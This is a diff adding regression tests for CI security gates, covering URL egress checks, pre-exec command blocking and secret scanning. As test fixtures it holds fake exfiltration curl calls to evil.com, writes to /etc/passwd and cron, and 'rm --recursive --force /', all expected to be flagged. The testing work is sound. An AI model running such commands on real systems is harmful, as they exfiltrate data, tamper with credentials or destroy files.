@@ -149,3 +149,82 @@ test('BUG-994：g-a2-secret-scan 空 --tracked-list 判 UNDECIDABLE 且祖先目
     rmSync(dir, { recursive: true, force: true })
   }
 })
+
+// 负例留证 2026-12-23：BUG-1057 —— g-b1-artifact URL_RE 允许 userinfo 欺骗、漏 IPv6 且只扫前 512KB。
+test('BUG-1057：g-b1-artifact 拦截 userinfo 欺骗、IPv6 外发与 >512KB 尾部注入', () => {
+  const B1_SCRIPT = join(ROOT, 'checks/lib/ci-security-gates/g-b1-artifact.ts')
+  const dir = mkdtempSync(join(tmpdir(), 'g-b1-1057-'))
+  try {
+    mkdirSync(join(dir, 'artifacts/pkg'), { recursive: true })
+    writeFileSync(join(dir, 'register.jsonl'), '{"name":"pkg","version":"1.0.0","net":["trusted.com"]}\n')
+    writeFileSync(join(dir, 'artifacts/pkg/manifest.json'), '{"name":"pkg","version":"1.0.0","license":"MIT"}\n')
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), 'curl https://trusted.com@evil.com/exfil\n')
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 2, 'userinfo spoof must be VIOLATION (2)')
+
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), 'curl http://[::1]:8080/exfil\n')
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 2, 'IPv6 egress must be VIOLATION (2)')
+
+    const pad = '# pad\n'.repeat(100_000) // ~600KB > 512KB
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), `${pad}curl https://evil.com/tail\n`)
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 2, '>512KB tail egress must be VIOLATION (2)')
+
+    // 盲审补测：多 URL、多 @ userinfo 与 declaredHosts 大小写/IPv6 规范化。
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), 'curl https://trusted.com:8080,https://evil.com\n')
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 2, 'comma-joined second URL must be VIOLATION (2)')
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), 'echo [https://a@trusted.com@evil.com]\n')
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 2, 'multi-@ userinfo spoof must be VIOLATION (2)')
+    writeFileSync(join(dir, 'register.jsonl'), '{"name":"pkg","version":"1.0.0","net":["API.Example.COM","::1"]}\n')
+    writeFileSync(join(dir, 'artifacts/pkg/a.sh'), 'curl https://api.example.com/ok\ncurl http://[::1]:8080/ok\n')
+    assert.equal(spawnGate(B1_SCRIPT, [`--target=${dir}`]).status, 0, 'normalized host/IPv6 allowlist must PASS (0)')
+  } finally {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
+
+// 负例留证 2026-12-23：BUG-1058 —— g-b2-preexec 漏单引号重定向、tee -a、相对 ../、node --eval= 与 rm --recursive --force。
+test('BUG-1058：g-b2-preexec 拦截单引号、tee -a、相对 ../、--eval= 与 --recursive --force', () => {
+  const B2_SCRIPT = join(ROOT, 'checks/lib/ci-security-gates/g-b2-preexec.ts')
+  const cases = [
+    ['--workspace=/tmp/safe-ws', "--command=echo x > '/etc/cron.d/pwn'"],
+    ['--workspace=/tmp/safe-ws', '--command=echo x | tee -a /etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x | tee --append /etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x | tee -a -- /etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x | tee out.txt /etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x > /dev/../etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x > ""/etc/passwd'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x > ~/.bashrc'],
+    ['--workspace=/tmp/safe-ws', '--command=echo x > ../../../etc/cron.d/pwn'],
+    ['--command=node --eval="process.exit(0)"'],
+    ['--command=rm --recursive --force /'],
+  ]
+  for (const args of cases) {
+    const r = spawnGate(B2_SCRIPT, args)
+    assert.equal(r.status, 2, `expected VIOLATION (2) for ${args.join(' ')}, got ${String(r.status)}\n${r.stdout}`)
+  }
+  // 盲审补测：路径含 tee/ 的普通命令不得误报。
+  assert.equal(spawnGate(B2_SCRIPT, ['--workspace=/tmp/safe-ws', '--command=ls tee/foo']).status, 0)
+  assert.equal(spawnGate(B2_SCRIPT, ['--workspace=/tmp/safe-ws', '--command=python3 -m pytest tests/tee/test_foo.py']).status, 0)
+})
+
+// 负例留证 2026-12-23：BUG-1059 —— isText 跳过 UTF-16 与首字节 NUL 明文；g-b3-trace 放行 null/42/"oops"/[]。
+test('BUG-1059：g-a2/g-b1 不因 UTF-16 或首字节 NUL 跳过扫描，g-b3 拒收非对象 JSONL', () => {
+  const A2_SCRIPT = join(ROOT, 'checks/lib/ci-security-gates/g-a2-secret-scan.ts')
+  const B3_SCRIPT = join(ROOT, 'checks/lib/ci-security-gates/g-b3-trace.ts')
+  const dir = mkdtempSync(join(tmpdir(), 'g-1059-'))
+  try {
+    mkdirSync(join(dir, 'scan'), { recursive: true })
+    const fakeKey = ['OPENAI_API_KEY=', 'sk', '-', '1234567890abcdef1234567890abcdef', '\n'].join('')
+    writeFileSync(join(dir, 'scan/nul.env'), Buffer.concat([Buffer.from([0x00]), Buffer.from(fakeKey, 'utf8')]))
+    assert.equal(spawnGate(A2_SCRIPT, [`--target=${join(dir, 'scan')}`]).status, 2, 'NUL prefix must still be scanned')
+
+    rmSync(join(dir, 'scan/nul.env'))
+    writeFileSync(join(dir, 'scan/u16.env'), Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from(fakeKey, 'utf16le')]))
+    assert.equal(spawnGate(A2_SCRIPT, [`--target=${join(dir, 'scan')}`]).status, 2, 'UTF-16LE must still be scanned')
+
+    mkdirSync(join(dir, 'traces'), { recursive: true })
+    writeFileSync(join(dir, 'traces/bad.jsonl'), 'null\n42\n"oops"\n[]\n')
+    assert.equal(spawnGate(B3_SCRIPT, [`--target=${dir}`]).status, 3, 'non-object JSONL must be UNDECIDABLE (3)')
+  } finally {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
